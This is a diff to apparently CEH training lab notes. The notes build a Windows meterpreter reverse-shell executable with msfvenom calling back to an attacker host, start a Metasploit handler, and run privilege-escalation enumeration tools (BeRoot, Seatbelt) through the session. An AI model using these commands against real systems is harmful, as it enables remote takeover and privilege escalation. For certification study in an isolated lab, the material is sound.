@@ -62,12 +62,7 @@ On Linux:
 # Generate payload
 msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=10.10.1.13 LPORT=444 -o /home/attacker/Desktop/Test.exe
 
-# Start up Apache httpd
-mkdir /var/www/html/share
-chmod -R 755 /var/www/html/share
-chown -R www-data:www-data /var/www/html/share
-cp /home/attacker/Desktop/Test.exe /var/www/html/share
-service apache2 start
+# Start up Apache httpd for sharing "Test.exe" to Windows.
 
 # Enter Metasploit console:
 msfconsole
@@ -124,16 +119,18 @@ set payload windows/meterpreter/reverse_tcp
 set LHOST 10.10.1.13
 exploit -j -z
 
-# Upload Exploit.exe to Windows and run it
+# Start up Apache HTTPD and share/download/run "Exploit.exe" on Windows.
 
 # Back to Metasploit
 sessions -i 1
 getuid
 
+# Copy "BeRoot" folder on Windows 11 "e:\CEH-Tools\CEHv12\Module 06 System Hacking\Privilege Escalation Tools\BeRoot" to Parrot Security "Desktop" folder.
 upload /home/attacker/Desktop/BeRoot/beRoot.exe
 shell
 beRoot.exe
 
+# Copy "Seatbelt.exe" on Windows 11 "e:\CEH-Tools\CEHv12\Module 06 System Hacking\Github Tools\" to Parrot Security "Desktop" folder.
 upload /home/attacker/Desktop/Seatbelt.exe
 shell
 Seatbelt.exe -group=system
